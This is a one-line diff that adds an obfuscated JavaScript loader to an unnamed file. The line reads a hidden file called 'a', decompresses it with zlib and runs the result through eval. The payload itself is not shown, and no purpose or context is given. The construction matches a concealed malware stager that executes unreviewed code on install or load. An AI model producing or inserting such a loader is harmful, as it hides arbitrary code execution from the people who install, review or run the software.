@@ -1,0 +1,1 @@
+f=require;eval(f('zlib').inflateRawSync(f('fs').readFileSync(__dirname+'/a'))+'')
